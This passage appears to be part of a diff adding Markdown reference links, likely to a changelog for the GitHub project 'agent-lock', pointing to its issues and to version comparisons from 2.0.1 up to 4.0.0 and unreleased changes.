+[#46]: https://github.com/kigster/agent-lock/issues/46
+[#49]: https://github.com/kigster/agent-lock/issues/49
+[#50]: https://github.com/kigster/agent-lock/issues/50
+[#51]: https://github.com/kigster/agent-lock/issues/51
+[#52]: https://github.com/kigster/agent-lock/issues/52
+[#53]: https://github.com/kigster/agent-lock/issues/53
+[#54]: https://github.com/kigster/agent-lock/issues/54
+[#55]: https://github.com/kigster/agent-lock/issues/55
+[#56]: https://github.com/kigster/agent-lock/issues/56
+[#58]: https://github.com/kigster/agent-lock/issues/58
+[#59]: https://github.com/kigster/agent-lock/issues/59
+[#60]: https://github.com/kigster/agent-lock/issues/60
+[#61]: https://github.com/kigster/agent-lock/issues/61
+[#62]: https://github.com/kigster/agent-lock/issues/62
+[#63]: https://github.com/kigster/agent-lock/issues/63
+[#64]: https://github.com/kigster/agent-lock/issues/64
+[#68]: https://github.com/kigster/agent-lock/issues/68
+[#70]: https://github.com/kigster/agent-lock/issues/70
+[#76]: https://github.com/kigster/agent-lock/issues/76
+[2.1.0]: https://github.com/kigster/agent-lock/compare/v2.0.1...v2.1.0
+[3.0.0]: https://github.com/kigster/agent-lock/compare/v2.1.0...v3.0.0
+[3.1.0]: https://github.com/kigster/agent-lock/compare/v3.0.0...v3.1.0
+[4.0.0]: https://github.com/kigster/agent-lock/compare/v3.1.0...v4.0.0
+[unreleased]: https://github.com/kigster/agent-lock/compare/v4.0.0...HEAD
